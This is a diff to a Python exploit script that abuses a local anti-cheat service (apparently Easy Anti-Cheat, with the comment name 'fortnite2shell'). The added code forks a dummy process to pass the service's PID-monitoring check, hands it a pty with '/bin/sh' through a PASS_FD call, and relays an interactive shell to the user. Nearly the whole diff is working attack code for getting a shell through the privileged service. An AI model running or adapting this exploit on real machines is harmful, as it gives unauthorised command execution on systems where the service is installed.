@@ -1,8 +1,14 @@
 import os
+import sys
 import fcntl
 import socket
 import datetime
 import io
+import select
+import termios
+import tty
+import signal
+import atexit
 from enum import IntEnum
 from cryptography import x509
 from cryptography.hazmat.primitives import hashes, serialization
@@ -92,6 +98,7 @@ class EACSession:
 	PROTO_VER = 1
 
 	class Op(IntEnum):
+		MONITOR_PID = 0x01
 		IDENTIFY    = 0x03
 		LOAD_MODULE = 0x05
 		VERSION     = 0x07
@@ -136,6 +143,15 @@ class EACSession:
 		status = int.from_bytes(res.read(4), "little")
 		return status, res.read()
 
+	def cmd_monitor_pid(self, pid: int, thread: int):
+		status, body = self.call(
+			self.Op.MONITOR_PID,
+			pid.to_bytes(4, "little") +
+			thread.to_bytes(4, "little")
+		)
+		assert status == 0
+		assert body == b""
+
 	def cmd_version(self):
 		status, body = self.call(self.Op.VERSION)
 		assert status == 0
@@ -168,10 +184,79 @@ class EACSession:
 			raise Exception(f"LOAD_MODULE returned status={hex(status)} res={hex(res)}")
 		assert res == 0
 
+	def cmd_pass_fd(self, fd: int, data: bytes) -> int:
+		payload = (123).to_bytes(4, "little")
+		payload += len(data).to_bytes(4, "little")
+		payload += data.ljust(0x400, b"\x00")
+		status, body = eac.call(eac.Op.PASS_FD, payload, fd=fd)
+		status_hi = int.from_bytes(body, "little")
+		return status | (status_hi << 32)
+
 	def __exit__(self, exc_type, exc, tb):
 		self.sock.close()
 
 with EACSession() as eac:
 	print("Service version: v" + eac.cmd_version())
 	#eac.cmd_identify("fortnite2shell", "fortnite2shell", os.urandom(16).hex())  # not actually necessary
+
+	print("Sending signed module...")
 	eac.cmd_load_module(mfd, mfd_len)
+
+	print("Sending pty fd...")
+
+	master_fd, slave_fd = os.openpty()
+
+	child = os.fork()
+	if child == 0: # dummy pid that does nothing, to appease cmd_monitor_pid
+		signal.pause()
+		os._exit(0)
+	try:
+		eac.cmd_monitor_pid(child, 0)
+		assert eac.cmd_pass_fd(slave_fd, b"/bin/sh") == 0
+	finally:
+		os.kill(child, signal.SIGKILL) # we don't need it anymore
+
+	os.close(slave_fd)
+
+	print("Waiting for shell...")
+
+	ESC = bytes([0x1d])  # ^]
+	stdin_fd = sys.stdin.fileno()
+	stdout_fd = sys.stdout.fileno()
+
+	def write_all(fd, data):
+		while data:
+			data = data[os.write(fd, data):]
+
+	def sync_winsize(*_):
+		ws = fcntl.ioctl(stdin_fd, termios.TIOCGWINSZ, bytes(8))
+		fcntl.ioctl(master_fd, termios.TIOCSWINSZ, ws)
+	signal.signal(signal.SIGWINCH, sync_winsize)
+	sync_winsize()
+
+	old_attrs = termios.tcgetattr(stdin_fd)
+	tty.setraw(stdin_fd)
+	try:
+		while True:
+			r, _, _ = select.select([stdin_fd, master_fd], [], [])
+			if stdin_fd in r:
+				data = os.read(stdin_fd, 4096)
+				if not data:
+					break
+				i = data.find(ESC)
+				if i != -1:
+					write_all(master_fd, data[:i])
+					break
+				write_all(master_fd, data)
+			if master_fd in r:
+				try:
+					data = os.read(master_fd, 4096)
+				except OSError:  # master reports EIO, not EOF, at shell exit
+					break
+				if not data:
+					break
+				write_all(stdout_fd, data)
+	finally:
+		termios.tcsetattr(stdin_fd, termios.TCSADRAIN, old_attrs)
+		os.close(master_fd)
+		print("\nbye")
